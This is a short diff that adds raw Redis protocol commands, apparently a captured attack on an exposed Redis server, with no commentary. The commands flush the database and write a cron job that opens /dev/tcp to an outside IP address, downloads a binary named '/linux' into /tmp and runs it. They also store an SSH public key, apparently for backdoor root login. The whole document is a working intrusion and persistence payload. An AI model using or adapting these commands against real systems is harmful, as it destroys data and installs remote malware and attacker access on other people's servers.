@@ -1,0 +1,31 @@
+*2
+$6
+SELECT
+$1
+0
+*1
+$7
+FLUSHDB
+*3
+$3
+set
+$1
+x
+$351
+
+* * * * * if ! ps | grep -v grep | grep -q nXDtSjH7Km;then exec 6<>/dev/tcp/47.121.121.85/60133 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/nXDtSjH7Km ;fi && chmod +x /tmp/nXDtSjH7Km && /tmp/nXDtSjH7Km uldqbf1KZZoQnRtzbBWRCJhgSOB6akDZxkVvdOJKYIYGnhhrbROYDYhlT/1rbEbZxkVvdOtNa54OmhFufReFD5poVuFrblnGwUJkbONJYJ+ciuw3hTiWXJhl0z9i8c6m9MdAVm2y/WtGXg==
+
+*1
+$7
+FLUSHDB
+*3
+$3
+set
+$1
+x
+$411
+
+
+ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQCZh7PuIw0sqnlzZcJAYWJ8/vx4q/yfW1T2JIOlA9vO5RsoqgzUFxZmu8Nx7hgzufSCQ3RcL3hovAhfTMsKGH77qTTyZRSkteM/pojQEl/33ock1QhuCjv0HrrkOFj55Ij9gjQv6JSZsXNY+34IS7xFs/2BdqjHzQmNTYubsZl81doL0nDbEr6UWoR8ASwIEUn57nciP0OivpVG07Z34uNbCvLZIm8bF1DYD1W/B18QrvKWsyATBkl8Wa/6zXurAMoJby3QH2OdttrLHban8xboh7WohEEn3+/jNuGGgKgpQbxCHUryZ5twTKYRwrTQkGqlWaZj8MugRq1L8md2akOb root@localhost.localdomain
+
+
